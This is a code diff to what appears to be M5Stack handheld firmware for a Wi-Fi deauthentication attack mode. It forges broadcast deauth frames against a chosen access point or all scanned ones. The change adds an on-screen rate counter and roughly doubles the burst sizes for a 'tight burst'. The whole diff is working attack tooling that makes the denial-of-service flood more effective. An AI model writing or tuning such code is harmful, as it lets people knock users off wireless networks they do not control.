@@ -53,10 +53,11 @@ public:
             M5.Display.setTextSize(2);
             M5.Display.drawString(_all ? "ALL APs" : _ap[_sel-1].ssid, SCREEN_W/2, 46);
             M5.Display.setTextSize(1);
-            char s[32];
-            if (_all) snprintf(s, sizeof(s), "%d APs  %lu frames", _n, (unsigned long)_sent);
-            else      snprintf(s, sizeof(s), "ch%d  %lu frames",
-                               _ap[_sel-1].channel, (unsigned long)_sent);
+            char s[40];
+            if (_all) snprintf(s, sizeof(s), "%d APs  %lu  ~%d/s",
+                               _n, (unsigned long)_sent, _rate);
+            else      snprintf(s, sizeof(s), "ch%d  %lu  ~%d/s",
+                               _ap[_sel-1].channel, (unsigned long)_sent, _rate);
             M5.Display.drawString(s, SCREEN_W/2, 76);
             UI::footer("Stop", "Stop", "Stop");
         }
@@ -80,6 +81,7 @@ private:
         if (_n == 0) return;
         _all  = (_sel == 0);
         _mode = ATTACK; _sent = 0;
+        _rate = 0; _rateC = 0; _rateT = millis();
         WifiCtl::beginRaw(_all ? _ap[0].channel : _ap[_sel-1].channel);
     }
 
@@ -87,8 +89,8 @@ private:
         static const uint8_t bcast[6] = {0xff,0xff,0xff,0xff,0xff,0xff};
         uint8_t f[26];
         int len = WifiCtl::buildDeauth(f, bssid, bcast, 7);
-        if (WifiCtl::send(f, len)) ++_sent;
-        len = WifiCtl::buildDeauth(f, bssid, bcast, 1);
+        if (WifiCtl::send(f, len)) { ++_sent; ++_rateC; }
+        len = WifiCtl::buildDeauth(f, bssid, bcast, 1);   // + disassoc-style reason
         WifiCtl::send(f, len);
     }
 
@@ -96,12 +98,13 @@ private:
         if (_all) {
             for (int i = 0; i < _n; ++i) {
                 WifiCtl::setChannel(_ap[i].channel);
-                for (int k = 0; k < 3; ++k) blast(_ap[i].bssid);
+                for (int k = 0; k < 4; ++k) blast(_ap[i].bssid);
             }
         } else {
-            for (int k = 0; k < 16; ++k) blast(_ap[_sel-1].bssid);
+            for (int k = 0; k < 32; ++k) blast(_ap[_sel-1].bssid);  // tight burst
         }
-        if ((_sent & 0x3F) == 0) markDirty();
+        uint32_t now = millis();
+        if (now - _rateT >= 1000) { _rate = _rateC; _rateC = 0; _rateT = now; markDirty(); }
     }
 
     ApInfo _ap[MAX_SCAN_RESULTS];
@@ -109,4 +112,6 @@ private:
     Mode   _mode = PICK;
     bool   _all  = false;
     uint32_t _sent = 0;
+    int      _rate = 0, _rateC = 0;
+    uint32_t _rateT = 0;
 };
